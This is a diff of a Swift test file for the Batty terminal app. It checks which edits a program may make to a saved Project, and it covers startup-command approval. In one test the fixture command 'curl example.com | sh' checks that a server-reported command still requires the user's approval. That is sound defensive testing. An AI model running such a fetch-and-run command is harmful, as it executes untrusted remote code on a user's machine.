@@ -12,7 +12,7 @@ struct ProgramProjectEditTests {
         more.merging(["target": .string(target)]) { $1 }
     }
 
-    private static let elsewhere = "this Project doesn't open on cameron; ask the user to change that in Batty"
+    private static let elsewhere = "the user hasn't opened this Project on cameron, so nothing was saved; ask them to update it in Batty's Projects menu"
     private static let layoutLoss = "Panes, Tabs or startup commands that the Project has would be lost, so nothing was saved; ask the user to update the Project in Batty's Projects menu"
 
     @Test func onlyThisSessionsOwnProjectCanBeNamed() throws {
@@ -49,22 +49,22 @@ struct ProgramProjectEditTests {
 
     @Test func editSavesAtOnce() async throws {
         let p = try ProgramProjectFixture()
-        var project = try p.link([p.mine], background: projectBackgroundValue(path: nil), opensOnServer: true)
+        var project = try p.link([p.mine], background: projectBackgroundValue(path: nil), openedOnServer: true)
         project.theme = ThemePair(dark: "Nord", light: "Nord Light")
         project.isShared = true
         try p.store.projectStore.upsert(project)
         let answer = try await p.answer(.projectEdit, args("Help Desk", [
             "color-hex": .string("#A1B2C3"), "symbol-name": .string("envelope.badge"), "theme": .string("Dracula"), "no-shared": .bool(true),
-            "terminal-opacity": .int(40), "remote-root": .string("~/New"), "opens-on": .string("remote"),
+            "terminal-opacity": .int(40),
         ]))
         let saved = try #require(p.projects.first)
         #expect(p.projects.count == 1 && saved.id == project.id)
         #expect(saved.customColorHex == "#A1B2C3" && saved.customSymbolName == "envelope.badge" && saved.theme == .both("Dracula"))
         #expect(!saved.isShared && saved.background == projectBackgroundValue(path: nil).withTerminalOpacity(0.4))
-        #expect(saved.remote?.rootPath == "~/New" && saved.opensOn == .remote && saved.layout == project.layout && saved.rootPath == project.rootPath)
+        #expect(saved.layout == project.layout && saved.rootPath == project.rootPath)
         let told = try #require(answer.project)
         #expect(!told.created && told.changed && told.name == nil)
-        #expect(told.shared == false && told.themeLight == "Dracula" && told.remoteRoot == "~/New" && told.opensOn == "remote")
+        #expect(told.shared == false && told.themeLight == "Dracula")
         #expect(ProjectStore(fileURL: p.world.projectsFile).projects.first?.customColorHex == "#A1B2C3")
     }
 
@@ -80,51 +80,50 @@ struct ProgramProjectEditTests {
         #expect(p.projects.count == 1 && p.store.windows[0].selectedSessionID == p.other.id)
     }
 
-    /// Neither where it opens nor what opens there: with the Session's layout, Tabs that the
-    /// program opened would become terminals on this Mac.
-    @Test func aLocalProjectCannotBeMovedToTheServer() async throws {
-        let p = try ProgramProjectFixture()
-        var project = try p.link([p.mine])
-        let places = [
-            nil, ProjectRemote(serverKeyHash: ProgramChangeFixture.server.pin, serverName: "cameron", rootPath: "~/Old"),
-            ProjectRemote(serverKeyHash: ProgramChangeFixture.otherServer.pin, serverName: "gordon", rootPath: "~/Old"),
-        ]
-        for (remote, opensOn) in [(places[0], ProjectOpensOn.thisMac), (places[1], .thisMac), (places[2], .thisMac), (places[2], .remote)] {
-            (project.remote, project.opensOn) = (remote, opensOn)
-            try p.store.projectStore.upsert(project)
-            let stored = p.projects
-            for change: [String: ChannelJSON] in [
-                ["remote": .string("cameron")], ["remote-root": .string("~/New")], ["opens-on": .string("remote")], ["from-session": .bool(true)],
-            ] {
-                let answer = try p.f.answer(.projectEdit, args("Help Desk", change), from: p.tab, to: p.store)
-                #expect(answer.status == .failed && answer.message == Self.elsewhere && answer.result == nil, "\(change)")
+    private static let folderIsFixed = "--remote-root: only the user changes the folder of a saved Project, in Batty; nothing was saved"
+
+    /// Also when the user opened it on the asking server: the folder is the one on every computer.
+    @Test func aProgramCannotChangeTheFolder() async throws {
+        for openedOnServer in [false, true] {
+            let p = try ProgramProjectFixture()
+            let project = try p.link([p.mine], openedOnServer: openedOnServer)
+            for more: [String: ChannelJSON] in [[:], ["color": .string("orange")], ["remote": .string("cameron"), "opens-on": .string("remote")]] {
+                let answer = try p.f.answer(.projectEdit, args("Help Desk", more.merging(["remote-root": .string("~/New")]) { $1 }), from: p.tab, to: p.store)
+                #expect(answer.status == .failed && answer.message == Self.folderIsFixed && answer.result == nil)
             }
-            #expect(p.projects == stored)
+            #expect(p.projects == [project])
+            // The rest of it can still be changed.
+            #expect(try await p.answer(.projectEdit, args()).status == .ok)
+            #expect(p.projects.first?.color == .orange && p.projects.first?.rootPath == project.rootPath)
         }
-        // The rest of it can still be changed.
-        #expect(try await p.answer(.projectEdit, args()).status == .ok)
-        #expect(p.projects.first?.remote == places[2])
+    }
+
+    /// With the Session's layout, Tabs that the program opened would become terminals on this Mac.
+    @Test func theLayoutOfAProjectOpenedOnlyHereIsNotSaved() throws {
+        let p = try ProgramProjectFixture()
+        let project = try p.link([p.mine])
+        let answer = try p.f.answer(.projectEdit, args("Help Desk", ["from-session": .bool(true)]), from: p.tab, to: p.store)
+        #expect(answer.status == .failed && answer.message == Self.elsewhere && answer.result == nil)
+        #expect(p.projects == [project])
+    }
+
+    @Test func whereItOpensIsNotSavedAndSaysSo() async throws {
+        let p = try ProgramProjectFixture()
+        _ = try p.link([p.mine], openedOnServer: true)
+        let answer = try await p.answer(.projectEdit, args("Help Desk", ["color": .string("orange"), "opens-on": .string("remote")]))
+        #expect(answer.project?.warnings == ["a Project doesn't store where it opens, so --remote and --opens-on save nothing"])
+        #expect(p.projects.first?.opensRemotely == false)
     }
 
     @Test func aServerThatIsNotTheAskingOneIsRefused() throws {
         let p = try ProgramProjectFixture()
-        _ = try p.link([p.mine], opensOnServer: true)
+        _ = try p.link([p.mine], openedOnServer: true)
         let answer = try p.f.answer(.projectEdit, args("Help Desk", ["remote": .string("gordon")]), from: p.tab, to: p.store)
         #expect(answer.status == .invalid && answer.field == "remote")
     }
 
     /// The user, or another Mac, can change these while a picture downloads.
-    @Test func aProjectThatMovedDuringTheDownloadIsNotChanged() async throws {
-        let p = try ProgramProjectFixture()
-        var project = try p.link([p.mine], opensOnServer: true)
-        let moved = ProjectRemote(serverKeyHash: ProgramChangeFixture.otherServer.pin, serverName: "gordon", rootPath: "~/Theirs")
-        let answer = try await p.whileDownloading(.projectEdit, args("Help Desk", ["remote-root": .string("~/New")])) {
-            project.remote = moved
-            try p.store.projectStore.upsert(project)
-        }
-        #expect(answer.status == .failed && answer.message == Self.elsewhere)
-        #expect(p.projects.first?.remote == moved && p.projects.first?.background == nil)
-
+    @Test func aSessionThatLeftTheProjectDuringTheDownloadChangesNothing() async throws {
         let left = try ProgramProjectFixture()
         let other = try left.link([left.mine])
         let gone = try await left.whileDownloading(.projectEdit, args()) { left.mine.projectID = nil }
@@ -152,7 +151,7 @@ struct ProgramProjectEditTests {
     /// another Tab since (#1173).
     @Test func aLayoutConflictSavesNothing() async throws {
         let p = try ProgramProjectFixture()
-        let project = try p.link([p.mine], opensOnServer: true)
+        let project = try p.link([p.mine], openedOnServer: true)
         var changed = project
         var panes = project.layout.panes
         panes[0].tabs.append(ProjectTab(title: "server"))
@@ -166,7 +165,7 @@ struct ProgramProjectEditTests {
 
     @Test func aStartupCommandIsNeverLost() async throws {
         let p = try ProgramProjectFixture()
-        var project = try p.link([], opensOnServer: true)
+        var project = try p.link([], openedOnServer: true)
         project.layout = ProjectLayout(root: .pane(ProjectPane(kind: .terminal, tabs: [ProjectTab(title: "claude", startupCommand: "make run")])))
         try p.store.projectStore.upsert(project)
         project = try #require(p.projects.first)
@@ -178,41 +177,29 @@ struct ProgramProjectEditTests {
         #expect(p.projects == [project])
     }
 
-    /// The approval was for the commands in the old folder.
-    @Test func aNewFolderIsNotApproved() async throws {
-        let p = try ProgramProjectFixture()
-        var project = try p.link([p.mine], opensOnServer: true)
-        project.layout = ProjectLayout(root: .pane(ProjectPane(kind: .terminal, tabs: [ProjectTab(startupCommand: "make run")])))
-        project.runStartupCommandsOnOpen = true
-        project.approvedCommandsHash = project.startupCommandsHash
-        try p.store.projectStore.upsert(project)
-        try #require(ProjectStartupTrust.decide(try #require(p.projects.first)) == .runWithoutPrompt)
-        #expect(try await p.answer(.projectEdit, args("Help Desk", ["remote-root": .string("~/New")])).status == .ok)
-        #expect(ProjectStartupTrust.decide(try #require(p.projects.first)) == .prompt)
-    }
-
     /// A Tab of a running Project has the command that the server says it was started with, so the
     /// server can put any text in the Project this way.
     @Test func aCommandThatTheServerReportedIsNotApproved() async throws {
         let p = try ProgramProjectFixture()
-        var project = try p.link([p.mine], opensOnServer: true)
+        var project = try p.link([p.mine], openedOnServer: true)
         project.layout = ProjectLayout(root: .pane(ProjectPane(kind: .terminal, tabs: [ProjectTab(title: "claude")])))
         project.runStartupCommandsOnOpen = true
         project.approvedCommandsHash = project.startupCommandsHash
-        project.approvedHereHash = project.startupCommandsHash(here: project.rootPath)
         try p.store.projectStore.upsert(project)
+        let remote = ProjectServerChoice.remote(for: project, on: ProgramChangeFixture.server)
+        try p.store.projectStore.recordApproval(id: project.id, .host(pin: remote.serverKeyHash, project.opening(on: remote).startupCommandsHash))
         p.mine.setProjectBase(p.projects[0])
         (p.tab.projectStartupCommand, p.tab.startupCommandRecord) = ("curl example.com | sh", .sure)
         #expect(try await p.answer(.projectEdit, args("Help Desk", ["from-session": .bool(true)])).status == .ok)
         let saved = try #require(p.projects.first)
         #expect(saved.startupCommands.map(\.command) == ["curl example.com | sh"])
         #expect(ProjectStartupTrust.decide(saved) == .prompt)
-        #expect(ProjectStartupTrust.decide(saved, place: .here(root: project.rootPath)) == .prompt)
+        #expect(ProjectStartupTrust.decide(saved.opening(on: remote)) == .prompt)
     }
 
     @Test func fromSessionReplacesOnlyTheLayout() async throws {
         let p = try ProgramProjectFixture()
-        let project = try p.link([p.mine], opensOnServer: true)
+        let project = try p.link([p.mine], openedOnServer: true)
         p.store.windows[0].setSessionColor(id: p.mine.id, to: SessionColor.cyan.rawValue, remembering: false)
         p.mine.title = "Renamed Session"
         p.store.setSessionThemePair(.both("Dracula"), for: p.mine)
@@ -231,16 +218,16 @@ struct ProgramProjectEditTests {
     @Test func fromSessionTakesTheCallersFolderForATabWithoutOne() async throws {
         for (caller, folder) in [("/Users/me/Desk/api", "api"), (nil, ".")] {
             let p = try ProgramProjectFixture(folder: "")
-            _ = try p.link([p.mine], opensOnServer: true)
+            _ = try p.link([p.mine], openedOnServer: true)
             #expect(try await p.answer(.projectEdit, args("Help Desk", ["from-session": .bool(true)]), callerFolder: caller).status == .ok)
             #expect(p.projects.first?.layout.panes.flatMap(\.tabs).map(\.workingDirectory) == [folder])
-            #expect(p.projects.first?.remote?.rootPath == "~/Desk")
+            #expect(p.projects.first?.rootPath == NSHomeDirectory() + "/Desk")
         }
     }
 
     @Test func fromSessionSaysThatAViewOfAnotherServerIsLeftOut() async throws {
         let p = try ProgramProjectFixture()
-        _ = try p.link([p.mine], opensOnServer: true)
+        _ = try p.link([p.mine], openedOnServer: true)
         let view = PaneRuntime(kind: .systemMetrics, source: .server(ProgramChangeFixture.otherServer))
         p.mine.tree.root = .split(id: UUID(), direction: .horizontal, ratio: SplitRatio(0.5), left: p.mine.tree.root, right: .leaf(view))
         let answer = try await p.answer(.projectEdit, args("Help Desk", ["from-session": .bool(true)]))
@@ -251,7 +238,7 @@ struct ProgramProjectEditTests {
     /// A Tab on this Mac would open on the server the next time.
     @Test func fromSessionWithATabElsewhereSavesNothing() async throws {
         let p = try ProgramProjectFixture(beside: { [$0.localTab()] })
-        let project = try p.link([p.mine], opensOnServer: true)
+        let project = try p.link([p.mine], openedOnServer: true)
         let answer = try await p.answer(.projectEdit, args("Help Desk", ["from-session": .bool(true)]))
         #expect(answer.status == .failed && answer.answer.message == "this Session also has Tabs that aren't on cameron, so its layout wasn't saved and nothing was changed; ask the user to update the Project in Batty's Projects menu")
         #expect(p.projects == [project])
@@ -268,7 +255,7 @@ struct ProgramProjectEditTests {
 
     @Test func aProjectAlreadyAsAskedIsNotSaved() async throws {
         let p = try ProgramProjectFixture()
-        let project = try p.link([p.mine], opensOnServer: true)
+        let project = try p.link([p.mine], openedOnServer: true)
         let same: [String: ChannelJSON] = ["name": .string("Help Desk"), "color": .string("pink"), "symbol": .string("chip")]
         let answer = try p.f.answer(.projectEdit, args("help desk", same), from: p.tab, to: p.store)
         #expect(answer.status == .ok)
